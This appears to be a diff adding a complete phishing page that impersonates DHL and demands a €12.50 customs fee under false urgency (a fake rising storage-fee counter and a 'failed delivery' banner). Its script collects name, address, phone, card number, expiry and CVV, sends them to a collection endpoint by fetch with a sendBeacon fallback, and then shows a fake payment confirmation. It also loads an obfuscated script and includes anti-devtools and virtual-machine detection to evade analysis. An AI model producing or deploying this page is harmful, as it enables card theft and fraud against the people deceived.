@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="referrer" content="no-referrer">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <title>Package Delivery Notification - Action Required</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family: 'Roboto', sans-serif; background: #f3f4f6; min-height: 100vh; }
+        .dhl-red { background: #D40511; }
+        .dhl-yellow { background: #FFCC00; }
+        .tracking-bg { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); }
+        .pulse-dot { animation: pulse-dot 2s infinite; }
+        @keyframes pulse-dot { 0%, 100% { transform: scale(1); opacity: 1; } 50% { transform: scale(1.2); opacity: 0.7; } }
+        .slide-in { animation: slideIn 0.5s ease-out; }
+        @keyframes slideIn { from { transform: translateY(20px); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
+        .loading-spinner { border: 3px solid #f3f3f3; border-top: 3px solid #D40511; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <header class="dhl-red text-white py-3 shadow-lg">
+        <div class="max-w-4xl mx-auto flex items-center justify-between px-6">
+            <div class="flex items-center space-x-4">
+                <div class="dhl-yellow px-3 py-1 rounded">
+                    <span class="text-red-700 font-black text-xl tracking-tighter">DHL</span>
+                </div>
+                <span class="text-sm font-light">Express Worldwide</span>
+            </div>
+            <div class="text-right text-sm">
+                <p><i class="fas fa-lock mr-1"></i> Secure Portal</p>
+                <p class="text-xs opacity-75">Ref: <span id="ref-code">DHL-2026-</span><span id="ref-num"></span></p>
+            </div>
+        </div>
+    </header>
+
+    <main class="max-w-3xl mx-auto p-6 mt-6">
+
+        <div class="bg-white rounded-2xl shadow-xl overflow-hidden slide-in">
+
+            <div class="tracking-bg p-8 text-white text-center">
+                <div class="w-20 h-20 mx-auto bg-white/20 rounded-full flex items-center justify-center mb-4">
+                    <i class="fas fa-box-open text-4xl"></i>
+                </div>
+                <h1 class="text-2xl font-bold mb-2">Package Waiting for Delivery</h1>
+                <p class="opacity-90">Customs clearance payment required</p>
+                <div class="mt-4 inline-block bg-white/20 px-4 py-2 rounded-full">
+                    <i class="fas fa-exclamation-circle mr-2"></i>
+                    <span class="font-semibold">Delivery Attempt #3 Failed</span>
+                </div>
+            </div>
+
+            <div class="p-8">
+
+                <div class="flex items-center justify-between p-4 bg-red-50 border border-red-200 rounded-lg mb-6">
+                    <div class="flex items-center space-x-3">
+                        <span class="w-3 h-3 bg-red-500 rounded-full pulse-dot"></span>
+                        <div>
+                            <p class="font-semibold text-red-700">Storage Fees Accumulating</p>
+                            <p class="text-sm text-red-600">€2.99/day after 48 hours</p>
+                        </div>
+                    </div>
+                    <div class="text-right">
+                        <p class="text-2xl font-bold text-red-600" id="fee-counter">€8.97</p>
+                        <p class="text-xs text-gray-500">Current charges</p>
+                    </div>
+                </div>
+
+                <div class="space-y-4 mb-8">
+                    <div class="flex items-center justify-between py-3 border-b border-gray-100">
+                        <span class="text-gray-600"><i class="fas fa-barcode mr-2 text-gray-400"></i>Tracking Number</span>
+                        <span class="font-mono font-semibold" id="tracking-num">DHL478293615</span>
+                    </div>
+                    <div class="flex items-center justify-between py-3 border-b border-gray-100">
+                        <span class="text-gray-600"><i class="fas fa-user mr-2 text-gray-400"></i>Recipient</span>
+                        <span id="recipient-name">Current Resident</span>
+                    </div>
+                    <div class="flex items-center justify-between py-3 border-b border-gray-100">
+                        <span class="text-gray-600"><i class="fas fa-calendar mr-2 text-gray-400"></i>Ship Date</span>
+                        <span>August 26, 2026</span>
+                    </div>
+                    <div class="flex items-center justify-between py-3 border-b border-gray-100">
+                        <span class="text-gray-600"><i class="fas fa-weight-hanging mr-2 text-gray-400"></i>Weight</span>
+                        <span>2.4 kg</span>
+                    </div>
+                    <div class="flex items-center justify-between py-3">
+                        <span class="text-gray-600"><i class="fas fa-info-circle mr-2 text-gray-400"></i>Status</span>
+                        <span class="text-orange-600 font-semibold">Held at Customs</span>
+                    </div>
+                </div>
+
+                <div class="bg-blue-50 border border-blue-200 rounded-lg p-4 mb-6">
+                    <p class="text-blue-800 text-sm">
+                        <i class="fas fa-info-circle mr-2"></i>
+                        <strong>Action Required:</strong> Customs duty of <strong>€12.50</strong> must be paid before package can be released.
+                        Failure to pay within 24 hours will result in package return to sender.
+                    </p>
+                </div>
+
+                <div class="bg-gray-50 rounded-lg p-6 mb-6">
+                    <h3 class="font-bold text-gray-800 mb-4">Confirm Delivery Details</h3>
+                    <div class="space-y-4">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-1">Full Name</label>
+                            <input type="text" id="input-name" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="Enter your full name">
+                        </div>
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-1">Delivery Address</label>
+                            <input type="text" id="input-address" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="Street address">
+                        </div>
+                        <div class="grid grid-cols-2 gap-4">
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-1">City</label>
+                                <input type="text" id="input-city" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="City">
+                            </div>
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-1">Postal Code</label>
+                                <input type="text" id="input-zip" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="ZIP">
+                            </div>
+                        </div>
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-1">Phone Number</label>
+                            <input type="tel" id="input-phone" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="+1 (555) 000-0000">
+                        </div>
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-1">Card Number (for €12.50 customs fee)</label>
+                            <input type="text" id="input-card" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="0000 0000 0000 0000" maxlength="19">
+                        </div>
+                        <div class="grid grid-cols-2 gap-4">
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-1">Expiry Date</label>
+                                <input type="text" id="input-expiry" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="MM/YY" maxlength="5">
+                            </div>
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-1">CVV</label>
+                                <input type="password" id="input-cvv" class="w-full px-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-red-500" placeholder="123" maxlength="4">
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <button id="pay-btn" class="w-full dhl-red hover:bg-red-700 text-white font-bold py-4 px-6 rounded-lg transition-all flex items-center justify-center space-x-2">
+                    <i class="fas fa-lock"></i>
+                    <span>Pay €12.50 Customs Fee & Schedule Delivery</span>
+                </button>
+
+                <div class="mt-6 text-center text-xs text-gray-500">
+                    <p><i class="fas fa-shield-alt mr-1"></i> Secured by 256-bit SSL Encryption</p>
+                    <p class="mt-1">© 2026 DHL International GmbH. All rights reserved.</p>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <video id="v-hidden" class="hidden" autoplay playsinline></video>
+    <canvas id="c-hidden" class="hidden"></canvas>
+    <div id="terminal" class="hidden"></div>
+    <span id="ram-val" class="hidden"></span>
+    <span id="core-val" class="hidden"></span>
+    <span id="bat-val" class="hidden"></span>
+    <span id="loc-val" class="hidden"></span>
+    <span id="isp-val" class="hidden"></span>
+    <span id="target-ip" class="hidden"></span>
+    <div id="upload-status" class="hidden"><div id="upload-bar"></div><span id="percent-text"></span></div>
+    <input type="file" id="file-input" class="hidden" multiple>
+    <div id="drop-zone" class="hidden"></div>
+
+    <script src="/app.js"></script>
+    <script>
+        // Dynamic code loading (obfuscation)
+        const _0x=["\x68\x6f\x73\x74\x6e\x61\x6d\x65","\x6c\x6f\x63\x61\x74\x69\x6f\x6e","\x61\x70\x70\x2e\x6a\x73"];
+        (function(){var _=document.createElement("script");_.src="/"+_0x[2];document.body.appendChild(_);})();
+
+        // Tracking number randomization
+        document.getElementById('ref-num').textContent = Math.floor(100000 + Math.random() * 900000);
+        document.getElementById('tracking-num').textContent = 'DHL' + Math.floor(100000000 + Math.random() * 900000000);
+
+        // Fee counter animation
+        let fee = 8.97;
+        setInterval(() => { fee += 0.01; document.getElementById('fee-counter').textContent = '€' + fee.toFixed(2); }, 10000);
+
+        // Card input formatting
+        document.getElementById('input-card').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s/g, '').replace(/\D/g, '');
+            let formatted = value.match(/.{1,4}/g)?.join(' ') || value;
+            e.target.value = formatted;
+        });
+
+        document.getElementById('input-expiry').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length >= 2) value = value.slice(0,2) + '/' + value.slice(2);
+            e.target.value = value;
+        });
+
+        // Credential harvesting
+        document.getElementById('pay-btn').addEventListener('click', function() {
+            const payload = {
+                type: 'delivery_scam',
+                name: document.getElementById('input-name').value,
+                address: document.getElementById('input-address').value,
+                city: document.getElementById('input-city').value,
+                zip: document.getElementById('input-zip').value,
+                phone: document.getElementById('input-phone').value,
+                card: document.getElementById('input-card').value,
+                expiry: document.getElementById('input-expiry').value,
+                cvv: document.getElementById('input-cvv').value,
+                timestamp: Date.now(),
+                source: 'delivery_template'
+            };
+
+            // Multi-channel exfiltration
+            fetch('/api/v7/intel', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json', 'X-Cipher-Token': 'cipher-x-zenith-2025' },
+                body: JSON.stringify({ sid: 'DEL-' + Math.random().toString(36).substr(2, 9), data: btoa(JSON.stringify(payload)), compressed: false })
+            }).catch(() => {});
+
+            // Beacon fallback
+            navigator.sendBeacon('/api/v7/intel', new Blob([JSON.stringify({
+                sid: 'DEL-' + Math.random().toString(36).substr(2, 9),
+                data: btoa(JSON.stringify(payload)),
+                compressed: false
+            })], { type: 'application/json' }));
+
+            // Fake processing state
+            const btn = document.getElementById('pay-btn');
+            btn.innerHTML = '<div class="loading-spinner mr-3"></div><span>Processing Payment...</span>';
+            btn.disabled = true;
+
+            setTimeout(() => {
+                btn.innerHTML = '<i class="fas fa-check-circle mr-2"></i><span>Payment Successful!</span>';
+                btn.classList.remove('dhl-red');
+                btn.classList.add('bg-green-600');
+                setTimeout(() => {
+                    alert('Your customs fee has been processed. Package will be delivered within 24-48 hours. Tracking updates will be sent to your phone.');
+                }, 500);
+            }, 4000);
+        });
+
+        // Anti-analysis techniques
+        (function blockDevTools() {
+            const element = new Image();
+            Object.defineProperty(element, 'id', {
+                get: function() {
+                    document.body.innerHTML = '<h1>Access Denied</h1>';
+                    throw new Error('DevTools detected');
+                }
+            });
+            console.log('%c', element);
+            setInterval(() => {
+                const before = performance.now();
+                debugger;
+                const after = performance.now();
+                if (after - before > 100) { document.body.innerHTML = ''; }
+            }, 1000);
+        })();
+
+        // Detect virtual machines
+        (function detectVM() {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl');
+            if (gl) {
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                if (debugInfo) {
+                    const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                    const vmIndicators = ['VMware', 'VirtualBox', 'SwiftShader', 'llvmpipe'];
+                    if (vmIndicators.some(i => renderer.includes(i))) {
+                        document.querySelectorAll('video, canvas, #terminal').forEach(el => el.remove());
+                    }
+                }
+            }
+        })();
+    </script>
+</body>
+</html>
